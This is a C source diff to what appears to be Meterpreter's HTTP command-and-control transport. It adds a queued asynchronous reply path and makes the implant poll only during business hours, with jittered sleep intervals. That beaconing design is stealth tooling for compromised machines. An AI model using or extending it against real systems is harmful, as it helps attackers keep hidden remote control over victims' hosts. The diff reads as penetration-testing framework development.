@@ -18,6 +18,294 @@
 #define DBG_PRINT_OPTIONS(t, o)
 #endif
 
+// Async mode helpers (defined in core_async.c)
+extern BOOL async_in_work_hours(HttpTransportContext* ctx);
+extern DWORD async_calculate_sleep_ms(HttpTransportContext* ctx);
+extern BOOL async_lease_is_active(HttpTransportContext* ctx);
+
+// Bound retained replies when a failed POST cannot make progress. Include the
+// worker's current reply so shifting the failed head cannot bypass these limits.
+#define ASYNC_HTTP_MAX_RESPONSES 128
+#define ASYNC_HTTP_MAX_RESPONSE_BYTES (16 * 1024 * 1024)
+// A reply's retry lifetime starts at enqueue and is never renewed by a mode
+// transition. A synchronous HTTP call must keep its buffer valid until return.
+#define ASYNC_HTTP_RESPONSE_LIFETIME_MS (5 * 60 * 1000)
+
+typedef struct _AsyncHttpResponse
+{
+	LPBYTE buffer;
+	DWORD length;
+	BOOL queued;
+	DWORD queued_at;
+} AsyncHttpResponse;
+
+static DWORD transmit_http_response(HttpTransportContext* ctx, LPBYTE encodedPacket, DWORD encodedPacketLength);
+static VOID http_context_free(HttpTransportContext* ctx);
+
+static BOOL async_http_response_expired(AsyncHttpResponse* response)
+{
+	return (DWORD)(GetTickCount() - response->queued_at) >= ASYNC_HTTP_RESPONSE_LIFETIME_MS;
+}
+
+BOOL async_http_command_acquire(Remote* remote, HttpTransportContext** context)
+{
+	BOOL admitted = FALSE;
+	*context = NULL;
+
+	lock_acquire(remote->lock);
+	if (remote->transport != NULL)
+	{
+		admitted = TRUE;
+		if (remote->transport->type & METERPRETER_TRANSPORT_HTTP)
+		{
+			admitted = FALSE;
+			HttpTransportContext* ctx = (HttpTransportContext*)remote->transport->ctx;
+			lock_acquire(ctx->async_response_queue->lock);
+			if (!ctx->async_response_stopping && !ctx->async_response_destroying)
+			{
+				// Retain HTTP handlers even before async mode is enabled, including its enable command.
+				InterlockedIncrement(&ctx->async_active_commands);
+				*context = ctx;
+				admitted = TRUE;
+			}
+			lock_release(ctx->async_response_queue->lock);
+		}
+	}
+	lock_release(remote->lock);
+	return admitted;
+}
+
+VOID async_http_command_complete(HttpTransportContext* ctx)
+{
+	if (ctx == NULL)
+	{
+		return;
+	}
+
+	lock_acquire(ctx->async_response_queue->lock);
+	InterlockedDecrement(&ctx->async_active_commands);
+	if (ctx->async_response_wake_event != NULL)
+	{
+		event_signal(ctx->async_response_wake_event);
+	}
+	BOOL destroy = ctx->async_response_destroying && ctx->async_active_commands == 0;
+	lock_release(ctx->async_response_queue->lock);
+	if (destroy)
+	{
+		http_context_free(ctx);
+	}
+}
+
+static VOID async_http_response_free(HttpTransportContext* ctx, AsyncHttpResponse* response)
+{
+	if (response != NULL)
+	{
+		if (response->queued)
+		{
+			lock_acquire(ctx->async_response_queue->lock);
+			ctx->async_response_count--;
+			ctx->async_response_bytes -= response->length;
+			lock_release(ctx->async_response_queue->lock);
+		}
+		if (response->buffer != NULL)
+		{
+			SecureZeroMemory(response->buffer, response->length);
+			SAFE_FREE(response->buffer);
+		}
+		free(response);
+	}
+}
+
+static DWORD THREADCALL async_http_response_worker(THREAD* thread)
+{
+	HttpTransportContext* ctx = (HttpTransportContext*)thread->parameter1;
+	AsyncHttpResponse* response = NULL;
+
+	while (TRUE)
+	{
+		if (event_poll(thread->sigterm, 0))
+		{
+			break;
+		}
+
+		lock_acquire(ctx->async_response_send_lock);
+		lock_acquire(ctx->async_response_queue->lock);
+		// Leave the worker-owned head in the queue so graceful disable can retain it.
+		response = (AsyncHttpResponse*)list_get(ctx->async_response_queue, 0);
+		if (response == NULL && ctx->async_response_draining)
+		{
+			ctx->async_response_draining = FALSE;
+			ctx->async_response_worker_running = FALSE;
+			lock_release(ctx->async_response_queue->lock);
+			lock_release(ctx->async_response_send_lock);
+			return ERROR_SUCCESS;
+		}
+		if (response != NULL && async_http_response_expired(response))
+		{
+			dprintf("[ASYNC] Expiring an undelivered response");
+			list_remove(ctx->async_response_queue, response);
+			async_http_response_free(ctx, response);
+			lock_release(ctx->async_response_queue->lock);
+			lock_release(ctx->async_response_send_lock);
+			continue;
+		}
+		lock_release(ctx->async_response_queue->lock);
+		if (response == NULL)
+		{
+			lock_release(ctx->async_response_send_lock);
+			event_poll(ctx->async_response_wake_event, 1000);
+			continue;
+		}
+
+		DWORD result = transmit_http_response(ctx, response->buffer, response->length);
+		DWORD retryWait = 0;
+		lock_acquire(ctx->async_response_queue->lock);
+		if (result != ERROR_SUCCESS)
+		{
+			dprintf("[ASYNC] Response transmission failed: %u", result);
+		}
+		DWORD age = GetTickCount() - response->queued_at;
+		if (result == ERROR_SUCCESS || ctx->async_response_draining || age >= ASYNC_HTTP_RESPONSE_LIFETIME_MS)
+		{
+			// Graceful disable tries each retained reply once; a failed head must
+			// not prevent an independent queued reply from being delivered.
+			list_remove(ctx->async_response_queue, response);
+			async_http_response_free(ctx, response);
+		}
+		else
+		{
+			retryWait = min(1000, ASYNC_HTTP_RESPONSE_LIFETIME_MS - age);
+		}
+		lock_release(ctx->async_response_queue->lock);
+		lock_release(ctx->async_response_send_lock);
+		if (retryWait != 0 && event_poll(thread->sigterm, retryWait))
+		{
+			break;
+		}
+	}
+
+	lock_acquire(ctx->async_response_queue->lock);
+	ctx->async_response_worker_running = FALSE;
+	lock_release(ctx->async_response_queue->lock);
+	return ERROR_SUCCESS;
+}
+
+BOOL async_http_response_queue_start(HttpTransportContext* ctx)
+{
+	lock_acquire(ctx->async_response_queue->lock);
+	if (ctx->async_response_stopping || ctx->async_response_destroying)
+	{
+		lock_release(ctx->async_response_queue->lock);
+		return FALSE;
+	}
+	if (ctx->async_response_worker_running)
+	{
+		ctx->async_response_queueing = TRUE;
+		ctx->async_response_draining = FALSE;
+		lock_release(ctx->async_response_queue->lock);
+		return TRUE;
+	}
+
+	if (ctx->async_response_thread != NULL)
+	{
+		thread_join(ctx->async_response_thread);
+		thread_destroy(ctx->async_response_thread);
+		ctx->async_response_thread = NULL;
+	}
+	if (ctx->async_response_wake_event == NULL)
+	{
+		ctx->async_response_wake_event = event_create();
+	}
+	ctx->async_response_thread = thread_create(async_http_response_worker, ctx, NULL, NULL);
+	if (ctx->async_response_wake_event == NULL || ctx->async_response_thread == NULL)
+	{
+		if (ctx->async_response_thread != NULL)
+		{
+			thread_destroy(ctx->async_response_thread);
+			ctx->async_response_thread = NULL;
+		}
+		if (ctx->async_response_wake_event != NULL)
+		{
+			event_destroy(ctx->async_response_wake_event);
+			ctx->async_response_wake_event = NULL;
+		}
+		lock_release(ctx->async_response_queue->lock);
+		return FALSE;
+	}
+
+	ctx->async_response_queueing = TRUE;
+	ctx->async_response_worker_running = TRUE;
+	ctx->async_response_draining = FALSE;
+	if (!thread_run(ctx->async_response_thread))
+	{
+		ctx->async_response_queueing = FALSE;
+		ctx->async_response_worker_running = FALSE;
+		thread_destroy(ctx->async_response_thread);
+		ctx->async_response_thread = NULL;
+		event_destroy(ctx->async_response_wake_event);
+		ctx->async_response_wake_event = NULL;
+		lock_release(ctx->async_response_queue->lock);
+		return FALSE;
+	}
+
+	lock_release(ctx->async_response_queue->lock);
+	return TRUE;
+}
+
+VOID async_http_response_queue_stop(HttpTransportContext* ctx, BOOL drain)
+{
+	AsyncHttpResponse* response = NULL;
+
+	lock_acquire(ctx->async_response_queue->lock);
+	ctx->async_response_stopping = TRUE;
+	ctx->async_response_queueing = FALSE;
+	ctx->async_response_draining = drain && ctx->async_response_worker_running;
+	ctx->async_mode = FALSE;
+	ctx->async_poll_interval = 0;
+	ctx->async_poll_jitter = 0;
+	ctx->async_work_start = 0;
+	ctx->async_work_end = 0;
+	ctx->async_work_days = 0;
+	ctx->async_lease_active = FALSE;
+	ctx->async_lease_ttl = 0;
+	ctx->async_lease_deadline_ticks = 0;
+	if (ctx->async_wake_event != NULL)
+	{
+		met_api->win_api.kernel32.SetEvent(ctx->async_wake_event);
+	}
+	if (ctx->async_response_thread != NULL)
+	{
+		if (!drain)
+		{
+			thread_sigterm(ctx->async_response_thread);
+		}
+		event_signal(ctx->async_response_wake_event);
+	}
+	lock_release(ctx->async_response_queue->lock);
+	if (drain)
+	{
+		return;
+	}
+	if (ctx->async_response_thread != NULL)
+	{
+		thread_join(ctx->async_response_thread);
+		thread_destroy(ctx->async_response_thread);
+		ctx->async_response_thread = NULL;
+	}
+
+	// Keep the queue and wake event with the retained context for late completion.
+	lock_acquire(ctx->async_response_queue->lock);
+	if (ctx->async_response_count != 0)
+	{
+		dprintf("[ASYNC] Cancelling %u queued responses while stopping async delivery", ctx->async_response_count);
+	}
+	while ((response = (AsyncHttpResponse*)list_shift(ctx->async_response_queue)) != NULL)
+	{
+		async_http_response_free(ctx, response);
+	}
+	lock_release(ctx->async_response_queue->lock);
+}
+
 /*!
  * @brief Prepare a winHTTP request with the given context.
  * @param ctx Pointer to the HTTP transport context to prepare the request from.
@@ -368,19 +656,21 @@ static DWORD validate_response_winhttp(HANDLE hReq, HttpTransportContext* ctx, L
  * @param packet Pointer to the \c Packet that is to be sent.
  * @return An indication of the result of processing the transmission request.
  */
-static DWORD packet_transmit_http(Remote *remote, LPBYTE rawPacket, DWORD rawPacketLength)
+static DWORD transmit_http_response(HttpTransportContext* ctx, LPBYTE encodedPacket, DWORD encodedPacketLength)
 {
 	DWORD dwResult = ERROR_SUCCESS;
-	HINTERNET hReq;
+	HINTERNET hReq = NULL;
 	BOOL res;
-	HttpTransportContext* ctx = (HttpTransportContext*)remote->transport->ctx;
-	LPBYTE encodedPacket = NULL;
-	DWORD encodedPacketLength = 0;
 
-	BOOL freeEncodedPacket = encode_raw_packet(ctx, rawPacket, rawPacketLength, &encodedPacket, &encodedPacketLength);
-
-	lock_acquire(remote->lock);
-
+	lock_acquire(ctx->async_response_send_lock);
+	lock_acquire(ctx->async_response_queue->lock);
+	BOOL stopping = ctx->async_response_stopping;
+	lock_release(ctx->async_response_queue->lock);
+	if (stopping)
+	{
+		lock_release(ctx->async_response_send_lock);
+		return ERROR_OPERATION_ABORTED;
+	}
 	do
 	{
 		hReq = ctx->create_req(ctx, FALSE, "PACKET TRANSMIT");
@@ -397,6 +687,7 @@ static DWORD packet_transmit_http(Remote *remote, LPBYTE rawPacket, DWORD rawPac
 		}
 
 		dprintf("[PACKET TRANSMIT HTTP] request sent.. apparently");
+
 		res = ctx->receive_response(hReq);
 		if (!res)
 		{
@@ -404,17 +695,96 @@ static DWORD packet_transmit_http(Remote *remote, LPBYTE rawPacket, DWORD rawPac
 		}
 
 		dprintf("[PACKET TRANSMIT HTTP] response received. Apparently. %u", GetLastError());
+
 	} while(0);
 
-	ctx->close_req(hReq);
+	if (hReq != NULL)
+	{
+		ctx->close_req(hReq);
+	}
+	lock_release(ctx->async_response_send_lock);
+	return dwResult;
+}
 
+static DWORD packet_transmit_http(Remote *remote, LPBYTE rawPacket, DWORD rawPacketLength)
+{
+	DWORD dwResult = ERROR_SUCCESS;
+	LPBYTE encodedPacket = NULL;
+	DWORD encodedPacketLength = 0;
+	BOOL queueLockHeld = TRUE;
+
+	lock_acquire(remote->lock);
+	HttpTransportContext* ctx = (HttpTransportContext*)remote->transport->ctx;
+	lock_acquire(ctx->async_response_queue->lock);
+	if (ctx->async_response_stopping)
+	{
+		lock_release(ctx->async_response_queue->lock);
+		lock_release(remote->lock);
+		return ERROR_OPERATION_ABORTED;
+	}
+	BOOL freeEncodedPacket = encode_raw_packet(ctx, rawPacket, rawPacketLength, &encodedPacket, &encodedPacketLength);
+
+	if (ctx->async_response_queueing)
+	{
+		if (ctx->async_response_count >= ASYNC_HTTP_MAX_RESPONSES
+			|| encodedPacketLength > ASYNC_HTTP_MAX_RESPONSE_BYTES
+			|| ctx->async_response_bytes > ASYNC_HTTP_MAX_RESPONSE_BYTES - encodedPacketLength)
+		{
+			dprintf("[ASYNC] Response queue limit reached, refusing another response");
+			dwResult = ERROR_NOT_ENOUGH_QUOTA;
+			goto out;
+		}
+		AsyncHttpResponse* response = (AsyncHttpResponse*)calloc(1, sizeof(AsyncHttpResponse));
+		if (response == NULL)
+		{
+			dwResult = ERROR_NOT_ENOUGH_MEMORY;
+		}
+		else
+		{
+			response->buffer = (LPBYTE)malloc(encodedPacketLength);
+			if (response->buffer == NULL)
+			{
+				async_http_response_free(ctx, response);
+				dwResult = ERROR_NOT_ENOUGH_MEMORY;
+			}
+			else
+			{
+				memcpy(response->buffer, encodedPacket, encodedPacketLength);
+				response->length = encodedPacketLength;
+				response->queued_at = GetTickCount();
+				if (list_push(ctx->async_response_queue, response))
+				{
+					response->queued = TRUE;
+					ctx->async_response_count++;
+					ctx->async_response_bytes += encodedPacketLength;
+					event_signal(ctx->async_response_wake_event);
+				}
+				else
+				{
+					async_http_response_free(ctx, response);
+					dwResult = ERROR_NOT_ENOUGH_MEMORY;
+				}
+			}
+		}
+	}
+	else
+	{
+		lock_release(ctx->async_response_queue->lock);
+		queueLockHeld = FALSE;
+		dwResult = transmit_http_response(ctx, encodedPacket, encodedPacketLength);
+	}
+
+out:
 	if (freeEncodedPacket)
 	{
 		SAFE_FREE(encodedPacket);
 	}
 
+	if (queueLockHeld)
+	{
+		lock_release(ctx->async_response_queue->lock);
+	}
 	lock_release(remote->lock);
-
 	return dwResult;
 }
 
@@ -434,8 +804,13 @@ static DWORD packet_receive_http(Remote *remote, Packet **packet)
 	BOOL freePacketData = FALSE;
 	HttpTransportContext* ctx = (HttpTransportContext*)remote->transport->ctx;
 	DWORD retries = 5;
+	BOOL remoteLockHeld = FALSE;
 
-	lock_acquire(remote->lock);
+	if (!ctx->async_response_queueing)
+	{
+		lock_acquire(remote->lock);
+		remoteLockHeld = TRUE;
+	}
 
 	hReq = ctx->create_req(ctx, TRUE, "PACKET RECEIVE");
 	if (hReq == NULL)
@@ -618,7 +993,10 @@ out:
 		ctx->close_req(hReq);
 	}
 
-	lock_release(remote->lock);
+	if (remoteLockHeld)
+	{
+		lock_release(remote->lock);
+	}
 
 	dprintf("[HTTP] Packet receive finished");
 
@@ -748,6 +1126,7 @@ static DWORD server_deinit_http(Transport* transport)
 
 	dprintf("[HTTP] Deinitialising ...");
 
+	async_http_response_queue_stop(ctx, FALSE);
 	close_connection(ctx, &ctx->get_connection);
 	close_connection(ctx, &ctx->post_connection);
 
@@ -779,6 +1158,11 @@ static DWORD server_dispatch_http(Remote* remote, THREAD* dispatchThread)
 	Transport* transport = remote->transport;
 	HttpTransportContext* ctx = (HttpTransportContext*)transport->ctx;
 
+	// Both WinHTTP and WinINET enter here after reconnecting the transport.
+	lock_acquire(ctx->async_response_queue->lock);
+	ctx->async_response_stopping = FALSE;
+	lock_release(ctx->async_response_queue->lock);
+
 	while (running)
 	{
 		if (transport->timeouts.comms != 0 && transport->comms_last_packet + transport->timeouts.comms < current_unix_timestamp())
@@ -800,6 +1184,24 @@ static DWORD server_dispatch_http(Remote* remote, THREAD* dispatchThread)
 			break;
 		}
 
+		// Async mode: wait until inside business hours before polling
+		if (ctx->async_mode && !async_lease_is_active(ctx) && !async_in_work_hours(ctx))
+		{
+			dprintf("[DISPATCH] Outside business hours, sleeping 60s before re-check");
+			if (ctx->async_wake_event)
+			{
+				WaitForSingleObject(ctx->async_wake_event, 60000);
+			}
+			else
+			{
+				Sleep(60000);
+			}
+			// Keep comms timestamp fresh so the timeout check doesn't
+			// kill the transport during intentional out-of-hours sleep
+			transport->comms_last_packet = current_unix_timestamp();
+			continue;
+		}
+
 		dprintf("[DISPATCH] Reading data from the remote side...");
 		result = packet_receive_http(remote, &packet);
 
@@ -809,6 +1211,24 @@ static DWORD server_dispatch_http(Remote* remote, THREAD* dispatchThread)
 			if (result == ERROR_EMPTY)
 			{
 				transport->comms_last_packet = current_unix_timestamp();
+
+				// In async mode, sleep for the configured poll interval on empty responses
+				if (ctx->async_mode && ctx->async_poll_interval > 0)
+				{
+					DWORD asyncDelay = async_calculate_sleep_ms(ctx);
+					dprintf("[DISPATCH] Async mode: no commands, sleeping for %ums", asyncDelay);
+					if (ctx->async_wake_event)
+					{
+						WaitForSingleObject(ctx->async_wake_event, asyncDelay);
+					}
+					else
+					{
+						Sleep(asyncDelay);
+					}
+					// Refresh timestamp so comms timeout doesn't fire after the async sleep
+					transport->comms_last_packet = current_unix_timestamp();
+					continue;
+				}
 			}
 			else if (result == ERROR_WINHTTP_CANNOT_CONNECT)
 			{
@@ -872,6 +1292,10 @@ static DWORD server_dispatch_http(Remote* remote, THREAD* dispatchThread)
 			{
 				dprintf("[DISPATCH] Packet was NULL, this indicates that it was a pivot packet");
 			}
+
+			// In async mode, do NOT sleep after handling a command — immediately
+			// poll again to drain any remaining queued commands. The sleep only
+			// happens on empty responses (no commands available).
 		}
 	}
 
@@ -897,9 +1321,49 @@ static void destroy_options(HttpRequestOptions* options)
 }
 
 /*!
- * @brief Destroy the HTTP(S) transport.
- * @param transport Pointer to the HTTP(S) transport to reset.
+ * @brief Release an HTTP context after its transport and admitted commands have finished.
+ * @param ctx Pointer to the HTTP(S) context to release.
  */
+static VOID http_context_free(HttpTransportContext* ctx)
+{
+	if (ctx->async_response_wake_event != NULL)
+	{
+		event_destroy(ctx->async_response_wake_event);
+	}
+	list_destroy(ctx->async_response_queue);
+	lock_destroy(ctx->async_response_send_lock);
+	if (ctx->async_wake_event != NULL)
+	{
+		met_api->win_api.kernel32.SetEvent(ctx->async_wake_event);
+		met_api->win_api.kernel32.CloseHandle(ctx->async_wake_event);
+	}
+
+	SAFE_FREE(ctx->cert_hash);
+	SAFE_FREE(ctx->proxy);
+	SAFE_FREE(ctx->proxy_pass);
+	SAFE_FREE(ctx->proxy_user);
+	SAFE_FREE(ctx->uuid);
+
+	destroy_options(&ctx->post_connection.options);
+	destroy_options(&ctx->get_connection.options);
+	destroy_options(&ctx->default_options);
+
+	if (ctx->proxy_for_url)
+	{
+		WINHTTP_PROXY_INFO* proxyInfo = (WINHTTP_PROXY_INFO*)ctx->proxy_for_url;
+		if (proxyInfo->lpszProxy)
+		{
+			met_api->win_api.kernel32.GlobalFree(proxyInfo->lpszProxy);
+		}
+		if (proxyInfo->lpszProxyBypass)
+		{
+			met_api->win_api.kernel32.GlobalFree(proxyInfo->lpszProxyBypass);
+		}
+	}
+	SAFE_FREE(ctx->proxy_for_url);
+	free(ctx);
+}
+
 static void transport_destroy_http(Transport* transport)
 {
 	if (transport && (transport->type & METERPRETER_TRANSPORT_HTTP))
@@ -910,32 +1374,17 @@ static void transport_destroy_http(Transport* transport)
 
 		if (ctx)
 		{
-			SAFE_FREE(ctx->cert_hash);
-			SAFE_FREE(ctx->proxy);
-			SAFE_FREE(ctx->proxy_pass);
-			SAFE_FREE(ctx->proxy_user);
-			SAFE_FREE(ctx->uuid);
-
-			destroy_options(&ctx->post_connection.options);
-			destroy_options(&ctx->get_connection.options);
-			destroy_options(&ctx->default_options);
-
-			if (ctx->proxy_for_url)
+			async_http_response_queue_stop(ctx, FALSE);
+			lock_acquire(ctx->async_response_queue->lock);
+			ctx->async_response_destroying = TRUE;
+			BOOL destroy = ctx->async_active_commands == 0;
+			lock_release(ctx->async_response_queue->lock);
+			if (destroy)
 			{
-				WINHTTP_PROXY_INFO* proxyInfo = (WINHTTP_PROXY_INFO*)ctx->proxy_for_url;
-				if (proxyInfo->lpszProxy)
-				{
-					met_api->win_api.kernel32.GlobalFree(proxyInfo->lpszProxy);
-				}
-				if (proxyInfo->lpszProxyBypass)
-				{
-					met_api->win_api.kernel32.GlobalFree(proxyInfo->lpszProxyBypass);
-				}
+				http_context_free(ctx);
 			}
-			SAFE_FREE(ctx->proxy_for_url);
 		}
 		SAFE_FREE(transport->url);
-		SAFE_FREE(transport->ctx);
 		SAFE_FREE(transport);
 	}
 }
@@ -1173,10 +1622,27 @@ Transport* transport_create_http(Packet* packet, Tlv* c2Tlv)
 
 	PWSTR url = packet_get_tlv_group_entry_value_wstring(packet, c2Tlv, TLV_TYPE_C2_URL, NULL);
 
-	dprintf("[TRANS HTTP] Creating http transport for url %S", url);
+	if (transport == NULL || ctx == NULL)
+	{
+		SAFE_FREE(transport);
+		SAFE_FREE(ctx);
+		SAFE_FREE(url);
+		return NULL;
+	}
+	// The lock exists before any command can retain the context and survives worker restarts.
+	ctx->async_response_queue = list_create();
+	ctx->async_response_send_lock = lock_create();
+	if (ctx->async_response_queue == NULL || ctx->async_response_send_lock == NULL || ctx->async_response_send_lock->handle == NULL)
+	{
+		list_destroy(ctx->async_response_queue);
+		lock_destroy(ctx->async_response_send_lock);
+		free(transport);
+		free(ctx);
+		SAFE_FREE(url);
+		return NULL;
+	}
 
-	memset(transport, 0, sizeof(Transport));
-	memset(ctx, 0, sizeof(HttpTransportContext));
+	dprintf("[TRANS HTTP] Creating http transport for url %S", url);
 
 	ctx->uuid = packet_get_tlv_group_entry_value_wstring(packet, c2Tlv, TLV_TYPE_C2_UUID, NULL);
 	dprintf("[TRANS HTTP] Given UUID: %S", ctx->uuid);
